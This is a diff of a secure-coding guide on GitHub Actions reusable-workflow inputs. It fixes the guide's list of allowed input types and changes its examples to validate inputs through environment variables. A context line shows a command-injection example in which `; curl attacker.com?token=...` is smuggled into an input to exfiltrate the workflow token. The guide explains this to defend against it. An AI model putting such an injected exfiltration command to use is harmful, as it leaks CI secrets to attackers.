@@ -64,11 +64,11 @@ Reusable workflow inputs are user-controlled data. Validate all inputs before us
 
 ### Input Types and Validation
 
-GitHub Actions supports typed inputs with validation.
+A reusable workflow declares a type for each input.
 
-**Available Types**: `string`, `number`, `boolean`, `choice`, `environment`
+**Available Types**: `string`, `number`, `boolean`
 
-**Validation**: Type checking, required fields, choice restrictions
+**Validation**: Check string values at run time, before any step uses them
 
 ### Dangerous: Unvalidated String Input
 
@@ -99,42 +99,11 @@ Command executes: `./scripts/deploy.sh production; curl attacker.com?token=$GITH
 
 Token exfiltrated to attacker server.
 
-### Safe: Choice Input with Validation
+### `choice` and `environment` Are Not Available
 
-```yaml
-# .github/workflows/reusable-deploy.yml
-name: Reusable Deploy
-on:
-  workflow_call:
-    inputs:
-      environment:
-        required: true
-        type: choice
-        options:
-          - dev
-          - staging
-          - production
+A `workflow_call` input must be `boolean`, `number`, or `string`. The `choice` and `environment` types exist only under `workflow_dispatch`.
 
-permissions:
-  contents: read
-  id-token: write
-
-jobs:
-  deploy:
-    runs-on: ubuntu-latest
-    environment: ${{ inputs.environment }}
-    steps:
-      # Safe: choice type restricts to valid values
-      - uses: actions/checkout@b4ffde65f46336ab88eb53be808477a3936bae11  # v4.1.1
-
-      - uses: google-github-actions/auth@55bd3a7c6e2ae7cf1877fd1ccb9d54c0503c457c  # v2.1.2
-        with:
-          workload_identity_provider: ${{ secrets.WIF_PROVIDER }}
-          service_account: ${{ secrets.WIF_SERVICE_ACCOUNT }}
-
-      - name: Deploy to environment
-        run: ./scripts/deploy.sh ${{ inputs.environment }}
-```
+A caller can offer a `choice` on its own `workflow_dispatch` trigger and pass the value on. The reusable workflow receives a plain string and must validate it.
 
 ### Safe: String Input with Runtime Validation
 
@@ -158,10 +127,12 @@ jobs:
     runs-on: ubuntu-latest
     steps:
       - name: Validate environment input
+        env:
+          ENVIRONMENT: ${{ inputs.environment }}
         run: |
-          case "${{ inputs.environment }}" in
+          case "$ENVIRONMENT" in
             dev|staging|production)
-              echo "Valid environment: ${{ inputs.environment }}"
+              echo "Valid environment: $ENVIRONMENT"
               ;;
             *)
               echo "::error::Invalid environment. Allowed: dev, staging, production"
@@ -193,11 +164,11 @@ jobs:
 
 | Input Type | Use Case | Validation Strategy |
 | ---------- | -------- | ------------------- |
-| `choice` | Fixed set of values | GitHub validates automatically |
-| `string` | Free-form text | Runtime validation with allowlist or regex |
+| `string` | Fixed set of values | Runtime validation with allowlist |
+| `string` | Free-form text | Runtime validation with regex |
 | `number` | Numeric values | Type validation + range checking |
 | `boolean` | True/false flags | Type validated, safe for conditionals |
-| `environment` | Environment names | GitHub validates against repository environments |
+| `string` | Environment names | Runtime validation with allowlist |
 
 ### Complex Input Validation Example
 
@@ -232,9 +203,9 @@ jobs:
     steps:
       - name: Validate version format
         id: check
+        env:
+          VERSION: ${{ inputs.version }}
         run: |
-          VERSION="${{ inputs.version }}"
-
           # Validate semantic version format
           if [[ ! "$VERSION" =~ ^v[0-9]+\.[0-9]+\.[0-9]+(-[a-zA-Z0-9]+)?$ ]]; then
             echo "::error::Invalid version format. Expected: vX.Y.Z or vX.Y.Z-prerelease"
@@ -293,3 +264,8 @@ Reusable workflows can receive secrets explicitly or inherit all secrets. Always
 # Caller workflow
 jobs:
   deploy:
+    uses: ./.github/workflows/reusable-deploy.yml
+    with:
+      environment: production
+    secrets: inherit  # DANGEROUS: Passes all secrets
+```
